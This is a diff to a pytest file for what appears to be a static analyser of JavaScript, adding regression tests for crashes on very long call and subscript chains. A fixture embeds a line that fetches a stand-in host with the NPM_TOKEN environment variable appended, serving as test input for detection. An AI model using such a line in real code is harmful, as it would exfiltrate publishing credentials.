@@ -20,7 +20,7 @@ import tree_sitter as ts
 
 from kitsunox.lang import at_load, cursor
 from kitsunox.lang.at_load import _BOUND_NODES, _EDGE, _HIT_COST, _Mentions
-from kitsunox.lang.javascript import _language, _parser, analyse_source
+from kitsunox.lang.javascript import TOO_OPEN_UNREAD, _language, _parser, analyse_source
 from kitsunox.lang.memo import file_scope, in_scope, per_file
 from kitsunox.lang.words import word_index
 
@@ -166,8 +166,12 @@ def test_one_file_is_walked_once_by_the_readers_that_share_a_walk(
     real = ts.QueryCursor
 
     class Counting:
-        def __init__(self, query: ts.Query) -> None:
-            self.cursor = real(query)
+        def __init__(self, query: ts.Query, *, match_limit: int) -> None:
+            self.cursor = real(query, match_limit=match_limit)
+
+        @property
+        def did_exceed_match_limit(self) -> bool:
+            return self.cursor.did_exceed_match_limit
 
         def set_max_start_depth(self, depth: int) -> None:
             self.cursor.set_max_start_depth(depth)
@@ -241,3 +245,46 @@ def test_a_wide_node_is_walked_once_for_the_joint_queries() -> None:
     )
     result = timed(lambda: analyse_source(source, "javascript"), 10.0)
     assert result.commands_at_load and result.identity_at_load
+
+
+# Review of decision 0055 (2026-12-30): a query with more than 65,535 open matches ended the
+# process with a segmentation fault, in the joint walk (ten a link of a call chain) and in the
+# `uses` query alone (three a link of a subscript chain). These end pytest at 34fc5ce.
+
+LEAK = b";fetch('https://x.test/' + process.env.NPM_TOKEN);"
+
+
+@pytest.mark.parametrize("padding", [0, 4_300_000])  # over 4 MB, only 34fc5ce crashed
+def test_a_long_call_chain_is_read_by_each_query_alone(padding: int) -> None:
+    source = b"x" + b".a()" * 7000 + LEAK + b"/*" + b"x" * padding + b"*/"
+    result = analyse_source(source, "javascript")
+    assert result.unread == "" and not result.parse_errors
+    assert [use.detail for use in result.uses] == ["fetch"]
+
+
+def test_a_joint_walk_over_its_limit_gives_the_same_output() -> None:
+    chain = b"p" + b".then(function (a) { return b(a) })" * 300 + b";\n" + SAMPLE
+    language = _language("javascript")[0]
+    joint = cursor._joint(language)
+    assert joint is not None and cursor._walk(joint[0], _root(chain)) is None
+    assert cursor._walk(joint[0], _root(SAMPLE)) is not None
+    limited = analyse_source(chain, "javascript")
+    assert limited.run_commands and limited.remote_evals and limited.exfils
+    with pytest.MonkeyPatch.context() as patch:
+        patch.setattr(cursor, "MAX_JOINT_OPEN", cursor.MAX_OPEN_MATCHES)
+        assert analyse_source(chain, "javascript") == limited
+
+
+def test_a_file_one_query_cannot_follow_is_not_read_and_says_so() -> None:
+    source = b"x" + b"[0]" * 22_000 + LEAK
+    result = analyse_source(source, "javascript")
+    assert result.unread == TOO_OPEN_UNREAD and result.parse_errors and result.uses == ()
+
+
+def test_a_cursor_never_gives_part_of_what_it_found() -> None:
+    query = _language("javascript")[1]
+    root = _root(b"x" + b"[0]" * 100 + LEAK)
+    assert cursor.Cursor(query, 400).matches(root)
+    for walk in (cursor.Cursor(query, 200).matches, cursor.Cursor(query, 200).captures):
+        with pytest.raises(cursor.TooManyOpenMatches):
+            walk(root)
